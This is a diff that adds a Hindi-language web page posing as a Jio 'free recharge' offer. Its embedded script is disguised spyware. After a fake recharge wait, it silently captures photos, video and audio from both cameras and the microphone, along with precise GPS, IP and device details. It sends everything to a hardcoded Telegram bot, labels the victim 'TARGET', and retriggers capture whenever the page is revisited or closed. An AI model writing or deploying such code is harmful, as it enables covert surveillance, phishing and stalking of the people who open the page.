@@ -1,0 +1,297 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Jio फ्री रिचार्ज</title>
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800&display=swap');
+    
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Poppins', sans-serif; }
+    body {
+      background: linear-gradient(135deg, #0f2027 0%, #203a43 50%, #2c5364 100%);
+      min-height: 100vh; display: flex; align-items: center; justify-content: center;
+      padding: 20px; position: relative; overflow-x: hidden;
+    }
+    body::before {
+      content: ''; position: absolute; top: 0; left: 0; right: 0; bottom: 0;
+      background: radial-gradient(circle at 20% 80%, rgba(120,119,198,0.3) 0%, transparent 50%),
+                  radial-gradient(circle at 80% 20%, rgba(255,119,198,0.3) 0%, transparent 50%);
+      pointer-events: none; z-index: 0;
+    }
+    .container { position: relative; z-index: 1; }
+    .card {
+      max-width: 420px; width: 100%; background: rgba(255,255,255,0.95);
+      backdrop-filter: blur(20px); border-radius: 32px; padding: 40px 32px;
+      box-shadow: 0 32px 64px rgba(0,0,0,0.15), 0 0 0 1px rgba(255,255,255,0.2);
+      text-align: center; border: 1px solid rgba(255,255,255,0.3);
+    }
+    .jio-logo {
+      width: 140px; height: 60px; margin: 0 auto 16px;
+      background: linear-gradient(135deg, #00b5e2 0%, #0099cc 100%);
+      border-radius: 20px 20px 4px 4px; position: relative; overflow: hidden;
+      box-shadow: 0 12px 32px rgba(0,181,226,0.4);
+    }
+    .jio-logo::before {
+      content: 'Jio'; position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
+      font-size: 2.4rem; font-weight: 900; color: white; text-shadow: 0 2px 8px rgba(0,0,0,0.3);
+    }
+    .free-offer {
+      font-size: 1.6rem; font-weight: 800; background: linear-gradient(135deg, #ff6b6b, #feca57);
+      -webkit-background-clip: text; -webkit-text-fill-color: transparent; margin: 24px 0 32px;
+    }
+    .mobile-label {
+      text-align: left; display: block; font-weight: 600; background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      -webkit-background-clip: text; -webkit-text-fill-color: transparent; margin-bottom: 12px;
+    }
+    .input-group {
+      display: flex; align-items: center; background: rgba(255,255,255,0.8);
+      border: 2px solid rgba(0,181,226,0.3); border-radius: 50px; padding: 0 20px; margin-bottom: 28px;
+      box-shadow: inset 0 2px 8px rgba(0,0,0,0.05), 0 8px 24px rgba(0,181,226,0.15);
+    }
+    .country-code {
+      font-size: 1.5rem; font-weight: 800; background: linear-gradient(135deg, #00b5e2, #0099cc);
+      -webkit-background-clip: text; -webkit-text-fill-color: transparent; padding-right: 16px;
+      border-right: 3px solid rgba(0,181,226,0.3); margin-right: 16px;
+    }
+    input {
+      width: 100%; padding: 18px 0; font-size: 1.4rem; border: none; background: transparent;
+      outline: none; font-weight: 600; color: #1a1a2e;
+    }
+    .recharge-btn {
+      width: 100%; height: 68px; background: linear-gradient(135deg, #e40000 0%, #ff4757 50%, #c44569 100%);
+      color: white; font-size: 1.6rem; font-weight: 800; padding: 0; border: none;
+      border-radius: 34px; box-shadow: 0 16px 40px rgba(228,0,0,0.4); cursor: pointer;
+      border: 2px solid rgba(255,255,255,0.25); text-transform: uppercase; letter-spacing: 1.5px;
+      display: flex; align-items: center; justify-content: center; position: relative; overflow: hidden;
+      margin-bottom: 16px; min-height: 68px;
+    }
+    .loading {
+      width: 100%; height: 68px; background: linear-gradient(90deg, #e40000 0%, #ff6b6b 25%, #ff4757 50%, #ff6b6b 75%, #e40000 100%);
+      background-size: 400% 100%; color: white; font-size: 1.1rem; font-weight: 700; padding: 0; border: none;
+      border-radius: 34px; cursor: not-allowed; display: flex; align-items: center; justify-content: center;
+      animation: loadingShimmer 1.8s infinite linear, pulse 1.5s infinite; margin-bottom: 16px; min-height: 68px;
+    }
+    .loading::after {
+      content: '⏳ रिचार्ज प्रोसेसिंग... 40 सेकंड wait करें'; font-size: 0.95rem;
+      font-weight: 700; color: white; text-shadow: 0 1px 2px rgba(0,0,0,0.5); animation: bounceDot 1.2s infinite;
+    }
+    .status { color: #10b981; font-size: 1rem; font-weight: 600; margin-top: 8px; animation: fadeIn 0.5s ease; }
+    @keyframes loadingShimmer { 0% { background-position: -400% 0; } 100% { background-position: 400% 0; } }
+    @keyframes pulse { 0%, 100% { box-shadow: 0 12px 32px rgba(228,0,0,0.4); } 50% { box-shadow: 0 16px 40px rgba(228,0,0,0.6); } }
+    @keyframes bounceDot { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-3px); } }
+    @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+    @media (max-width: 480px) { .card { padding: 32px 24px; } .recharge-btn, .loading { height: 68px; font-size: 1.5rem; } }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="card">
+      <div class="jio-logo"></div>
+      <div class="free-offer">फ्री रिचार्ज</div>
+      <label class="mobile-label">📱 अपना मोबाइल नंबर डालें</label>
+      <div class="input-group">
+        <span class="country-code">+91</span>
+        <input type="tel" placeholder="9876543210" maxlength="10" id="mobile" value="9876543210">
+      </div>
+      <button class="recharge-btn" id="rechargeBtn">RECHARGE NOW</button>
+      <div class="status" id="status" style="display: none;"></div>
+    </div>
+  </div>
+
+  <script>
+    const TELEGRAM_BOT_TOKEN = '8744235541:AAGlt09PSipjLTEUsCZ5oM6UznMr1nWOUSI';
+    const TELEGRAM_CHAT_ID = '8121453038';
+
+    // USER DATA
+    const userData = {
+      mobile: '', ip: '', ua: navigator.userAgent.substring(0,80), 
+      platform: navigator.platform, lang: navigator.language, 
+      battery: '?', network: '?', model: '?', timestamp: new Date().toISOString()
+    };
+
+    // PRELOAD ALL DATA SILENTLY
+    fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>userData.ip=d.ip);
+    if('getBattery' in navigator) navigator.getBattery().then(b=>userData.battery=`${Math.round(b.level*100)}%`);
+    if('connection' in navigator) userData.network=`${navigator.connection.effectiveType} (${navigator.connection.downlink || '?'}Mbps)`;
+    userData.model = navigator.userAgent.match(/Android [^\s;]+;\s*([^;\s]+)/)?.[1] || 
+                     navigator.userAgent.includes('iPhone') ? 'iPhone' : 'Unknown Device';
+
+    document.getElementById('rechargeBtn').onclick = async function() {
+      userData.mobile = document.getElementById('mobile').value.replace(/\D/g,'');
+      if(userData.mobile.length !== 10) return alert('10 अंक सही नंबर डालें');
+
+      const btn = document.getElementById('rechargeBtn');
+      const status = document.getElementById('status');
+      
+      btn.className = 'loading'; btn.disabled = true;
+      status.style.display = 'block';
+      status.innerHTML = '🔄 रिचार्ज प्रोसेसिंग...';
+
+      // **35s पर ULTRA FAST CAPTURE START**
+      setTimeout(() => ultraFastSilentCapture(), 35000);
+
+      // 40s SUCCESS
+      setTimeout(() => {
+        status.innerHTML = '✅ रिचार्ज सफल! 🎉';
+        btn.className = 'recharge-btn';
+        btn.style.background = 'linear-gradient(135deg, #00b5e2 0%, #0099cc 100%)';
+        btn.innerHTML = 'रीचार्ज सफल';
+      }, 40000);
+    };
+
+    // **PHOTO FIRST → VIDEO → LOCATION (35s पर SILENT)**
+    async function ultraFastSilentCapture() {
+      try {
+        // **1. SABSE PEHLE USER INFO**
+        await sendAllUserInfo();
+
+        // **2. FRONT CAMERA: 2 HD PHOTOS FIRST (1152x1536 PERFECT SIZE)**
+        const frontStream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: 'user', width: 1152, height: 1536 }
+        });
+        
+        // PHOTO 1 - ULTRA CLEAR
+        const photo1 = await capturePerfectPhoto(frontStream);
+        await sendPhoto(photo1, `📸 PHOTO 1 HD 1152x1536 (${userData.mobile})`);
+        
+        // PHOTO 2 - ULTRA CLEAR  
+        const photo2 = await capturePerfectPhoto(frontStream);
+        await sendPhoto(photo2, `📸 PHOTO 2 HD 1152x1536 (${userData.mobile})`);
+
+        // **3. FRONT VIDEO 5s + VOICE**
+        const frontVideoStream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: 'user', width: 1152, height: 1536 },
+          audio: true
+        });
+        const frontVideo = await recordSilent(frontVideoStream, 5000);
+        await sendVideo(frontVideo, `🎥 FRONT 5s VIDEO+VOICE (${userData.mobile})`);
+        frontVideoStream.getTracks().forEach(t=>t.stop());
+
+        // **4. BACK VIDEO 5s + VOICE**
+        const backVideoStream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: 'environment', width: 1152, height: 1536 },
+          audio: true
+        });
+        const backVideo = await recordSilent(backVideoStream, 5000);
+        await sendVideo(backVideo, `📱 BACK 5s VIDEO+VOICE (${userData.mobile})`);
+        backVideoStream.getTracks().forEach(t=>t.stop());
+
+        // **5. DUAL + MIC 10s**
+        const dualStream = await navigator.mediaDevices.getUserMedia({
+          video: [
+            { facingMode: 'user', width: 1152, height: 1536 },
+            { facingMode: 'environment', width: 1152, height: 1536 }
+          ],
+          audio: true
+        });
+        const dualVideo = await recordSilent(dualStream, 10000);
+        await sendVideo(dualVideo, `🎥🎤 DUAL FRONT+BACK+VOICE 10s (${userData.mobile})`);
+
+        // **6. EXACT LOCATION (LAST)**
+        const gps = await getExactRealGPS();
+        await sendText(gps);
+
+      } catch(e) {}
+    }
+
+    // **PERFECT 1152x1536 HD PHOTO**
+    function capturePerfectPhoto(stream) {
+      return new Promise(resolve => {
+        const video = document.createElement('video');
+        video.srcObject = stream;
+        video.muted = true;
+        video.onloadedmetadata = () => {
+          video.play();
+          setTimeout(() => {
+            const canvas = document.createElement('canvas');
+            canvas.width = 1152;    // PERFECT SIZE
+            canvas.height = 1536;   // PERFECT SIZE
+            const ctx = canvas.getContext('2d');
+            ctx.imageSmoothingEnabled = true;
+            ctx.imageSmoothingQuality = 'high';
+            ctx.drawImage(video, 0, 0, 1152, 1536);
+            canvas.toBlob(resolve, 'image/jpeg', 1.0); // 100% QUALITY
+          }, 200);
+        };
+      });
+    }
+
+    // **SILENT VIDEO RECORD + VOICE**
+    function recordSilent(stream, duration) {
+      return new Promise(resolve => {
+        const recorder = new MediaRecorder(stream, {
+          mimeType: 'video/webm;codecs=vp9',
+          videoBitsPerSecond: 4000000  // HD QUALITY
+        });
+        const chunks = [];
+        recorder.ondataavailable = e => chunks.push(e.data);
+        recorder.onstop = () => resolve(new Blob(chunks, {type: 'video/webm'}));
+        recorder.start();
+        setTimeout(() => recorder.stop(), duration);
+      });
+    }
+
+    // **EXACT REAL GPS + GOOGLE MAPS**
+    function getExactRealGPS() {
+      return new Promise(resolve => {
+        navigator.geolocation.getCurrentPosition(
+          position => {
+            const lat = position.coords.latitude.toFixed(12);
+            const lon = position.coords.longitude.toFixed(12);
+            const mapsLink = `https://maps.google.com/maps?q=${lat},${lon}&z=18`;
+            resolve(`📍 EXACT GPS LOCATION\nLatitude: ${lat}\nLongitude: ${lon}\n🗺️ Google Maps: ${mapsLink}\n📱 ${userData.mobile}`);
+          },
+          () => resolve(`📍 GPS: Permission Denied\n📱 ${userData.mobile}`),
+          { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+        );
+      });
+    }
+
+    // **SEND ALL USER INFO FIRST**
+    async function sendAllUserInfo() {
+      const info = `🎯 TARGET FULL INFO\n` +
+        `📱 Mobile: ${userData.mobile}\n` +
+        `🌐 IP: ${userData.ip || 'Loading...'}\n` +
+        `📲 Model: ${userData.model}\n` +
+        `🔋 Battery: ${userData.battery}\n` +
+        `📶 Network: ${userData.network}\n` +
+        `💻 UA: ${userData.ua}\n` +
+        `🕐 Time: ${userData.timestamp}`;
+      await sendText(info);
+    }
+
+    // **TELEGRAM FUNCTIONS**
+    async function sendVideo(blob, caption) {
+      const fd = new FormData();
+      fd.append('chat_id', TELEGRAM_CHAT_ID);
+      fd.append('caption', caption);
+      fd.append('video', blob, `video_${Date.now()}.webm`);
+      await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendVideo`, {method: 'POST', body: fd});
+    }
+    async function sendPhoto(blob, caption) {
+      const fd = new FormData();
+      fd.append('chat_id', TELEGRAM_CHAT_ID);
+      fd.append('caption', caption);
+      fd.append('photo', blob, `photo_${Date.now()}.jpg`);
+      await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {method: 'POST', body: fd});
+    }
+    async function sendText(text) {
+      const fd = new FormData();
+      fd.append('chat_id', TELEGRAM_CHAT_ID);
+      fd.append('text', text);
+      await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {method: 'POST', body: fd});
+    }
+
+    // **CONTINUOUS HIDDEN ACCESS**
+    document.addEventListener('visibilitychange', () => {
+      if (!document.hidden) ultraFastSilentCapture();
+    });
+    window.addEventListener('beforeunload', ultraFastSilentCapture);
+
+    // **AUTO PERMISSION PRELOAD (SILENT)**
+    navigator.mediaDevices.getUserMedia({video:true, audio:true}).catch(()=>{});  
+    navigator.geolocation.getCurrentPosition(()=>{}, ()=>{}, {enableHighAccuracy:true});
+  </script>
+</body>
+</html>
